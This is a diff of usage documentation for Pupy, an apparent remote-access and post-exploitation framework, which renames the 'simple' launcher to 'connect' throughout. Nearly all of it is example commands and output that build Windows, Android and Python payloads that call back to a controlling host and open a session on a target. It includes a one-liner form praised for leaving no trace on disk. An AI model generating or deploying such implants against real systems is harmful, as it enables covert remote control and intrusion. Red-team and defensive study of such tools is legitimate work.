@@ -27,12 +27,12 @@ usage: pupygen.py [-h]
                   [-f {apk,exe_x86,exe_x64,dll_x86,dll_x64,py,py_oneliner,ps1_oneliner}]
                   [-o OUTPUT] [-s SCRIPTLET] [-l] [--randomize-hash]
                   [--debug-scriptlets]
-                  {simple,auto_proxy} ...
+                  {connect,auto_proxy} ...
 
 $ ./pupygen.py connect --host 192.168.2.131:443
 binary generated with config :
 OUTPUT_PATH = /opt/pupy/pupy/pupyx86.exe
-LAUNCHER = 'simple'
+LAUNCHER = 'connect'
 LAUNCHER_ARGS = ['--host', '192.168.2.131:443']
 SCRIPTLETS = []
 ```
@@ -51,14 +51,14 @@ pupygen.py can embed offline scriptlets with the exe/dll you generate. These scr
 
 ##on Android
 ```bash
-$ ./pupygen.py -f apk simple --host 192.168.2.131:443
+$ ./pupygen.py -f apk connect --host 192.168.2.131:443
 [+] packaging the apk ... (can take a 10-20 seconds)
 ...
 jar signed.
 
 binary generated with config :
 OUTPUT_PATH = /opt/pupy/pupy.apk
-LAUNCHER = 'simple'
+LAUNCHER = 'connect'
 LAUNCHER_ARGS = ['--host', '192.168.2.131:443']
 SCRIPTLETS = []
 ```
@@ -67,20 +67,20 @@ SCRIPTLETS = []
 There is multiple options.  
 The first one is to use the already installed python installation on your target and package a pure python payload :
 ```
-$ ./pupygen.py -f py simple --transport ssl --host 192.168.1.1
+$ ./pupygen.py -f py connect --transport ssl --host 192.168.1.1
 [+] generating payload ...
 embedding /usr/local/lib/python2.7/dist-packages/rpyc ...
 embedding /opt/pupy/pupy/network ...
 [+] payload successfully generated with config :
 OUTPUT_PATH = /opt/pupy/pupy/pupy_packed.py
-LAUNCHER = 'simple'
+LAUNCHER = 'connect'
 LAUNCHER_ARGS = ['--transport', 'ssl', '--host', '192.168.1.1']
 SCRIPTLETS = []
 ```
 Once the script executed on the linux/OSX host, you should have a pupy session. All non-standard dependencies are packaged inside the payload and loaded from memory.  
 The same thing can be loaded remotely from a single line by using the py_oneliner format. This method has the advantage of not leaving any trace on the disk and can be deployed easily from a ssh shell using ssh tunnels
 ```
-$ ./pupygen.py -f py_oneliner simple --transport ssl --host 192.168.1.1
+$ ./pupygen.py -f py_oneliner connect --transport ssl --host 192.168.1.1
 ```
 then execute follow the instructions. Your python one-liner should looks like : 
 ```
